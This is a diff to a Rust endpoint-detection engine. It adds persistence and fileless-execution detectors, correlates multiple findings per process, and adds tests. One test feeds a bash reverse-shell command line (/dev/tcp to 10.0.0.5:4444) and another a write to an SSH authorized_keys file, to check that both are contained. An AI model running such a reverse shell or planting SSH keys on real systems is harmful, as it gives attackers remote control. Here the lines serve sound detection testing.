@@ -6,11 +6,11 @@
 
 use crate::event::{FileEvent, Finding, NetworkEvent, ProcessEvent};
 use crate::evidence::Evidence;
-use crate::lineage;
 use crate::network::NetworkDetector;
 use crate::policy::{Decision, Mode, Policy};
 use crate::ransomware::RansomwareDetector;
 use crate::signature::SignatureDb;
+use crate::{fileless, lineage, persistence};
 
 pub struct Engine {
     pub evidence: Evidence,
@@ -40,11 +40,18 @@ impl Engine {
     }
 
     fn record(&mut self, key: &str, now_ms: u64, finding: Option<Finding>) -> Outcome {
-        if let Some(ref f) = finding {
+        self.record_multi(key, now_ms, finding.into_iter().collect())
+    }
+
+    /// Record several findings for one event under the same correlation key. Each distinct
+    /// finding adds to the evidence; the most severe one is reported back.
+    fn record_multi(&mut self, key: &str, now_ms: u64, findings: Vec<Finding>) -> Outcome {
+        for f in &findings {
             self.evidence.add(key, now_ms, f);
         }
         let score = self.evidence.score(key, now_ms);
         let decision = self.policy.decide(score);
+        let finding = findings.into_iter().max_by_key(|f| f.severity.weight());
         Outcome {
             finding,
             score,
@@ -62,18 +69,26 @@ impl Engine {
         self.signatures.match_hash(sha256)
     }
 
-    /// Feed a filesystem event. Ransomware evidence correlates under one key so bulk
-    /// encryption adds up across many files.
+    /// Feed a filesystem event. A write to a persistence location is reported on its own
+    /// (correlated under `persistence`); otherwise ransomware evidence correlates under one key
+    /// so bulk encryption adds up across many files.
     pub fn on_file(&mut self, ev: &FileEvent, now_ms: u64) -> Outcome {
+        if let Some(f) = persistence::inspect(ev) {
+            return self.record("persistence", now_ms, Some(f));
+        }
         let finding = self.ransomware.observe(ev, now_ms);
         self.record("ransomware", now_ms, finding)
     }
 
-    /// Feed a process-execution event, correlated per pid.
+    /// Feed a process-execution event, correlated per pid. Lineage and fileless-execution
+    /// signals both count toward the same process's evidence.
     pub fn on_process(&mut self, ev: &ProcessEvent, now_ms: u64) -> Outcome {
-        let finding = lineage::inspect(ev);
+        let findings = [lineage::inspect(ev), fileless::inspect(ev)]
+            .into_iter()
+            .flatten()
+            .collect();
         let key = format!("proc:{}", ev.pid);
-        self.record(&key, now_ms, finding)
+        self.record_multi(&key, now_ms, findings)
     }
 
     /// Feed a network event, correlated per remote IP.
@@ -87,7 +102,7 @@ impl Engine {
 #[cfg(test)]
 mod tests {
     use super::*;
-    use crate::event::{FileEvent, FileOp, NetworkEvent, ProcessEvent};
+    use crate::event::{FileEvent, FileOp, NetworkEvent, ProcessEvent, Severity};
 
     const EICAR: &[u8] = b"X5O!P%@AP[4\\PZX54(P^)7CC)7}$EICAR-STANDARD-ANTIVIRUS-TEST-FILE!$H+H*";
 
@@ -138,6 +153,37 @@ mod tests {
         };
         let o = e.on_process(&ev, 0);
         assert!(o.finding.is_some());
+        assert_eq!(o.decision, Decision::Contain);
+    }
+
+    #[test]
+    fn persistence_write_is_contained_in_auto() {
+        let mut e = Engine::new(Mode::Auto);
+        let ev = FileEvent {
+            path: "/home/u/.ssh/authorized_keys".to_string(),
+            op: FileOp::Create,
+            entropy: None,
+            ext_changed: false,
+        };
+        let o = e.on_file(&ev, 0);
+        assert!(o.finding.is_some());
+        assert_eq!(o.decision, Decision::Contain);
+    }
+
+    #[test]
+    fn fileless_reverse_shell_is_contained_in_auto() {
+        let mut e = Engine::new(Mode::Auto);
+        let ev = ProcessEvent {
+            pid: 55,
+            name: "bash".to_string(),
+            parent: "bash".to_string(),
+            exe_path: "/usr/bin/bash".to_string(),
+            cmdline: "bash -i >& /dev/tcp/10.0.0.5/4444 0>&1".to_string(),
+            euid: 1000,
+            ruid: 1000,
+        };
+        let o = e.on_process(&ev, 0);
+        assert_eq!(o.finding.unwrap().severity, Severity::Critical);
         assert_eq!(o.decision, Decision::Contain);
     }
 
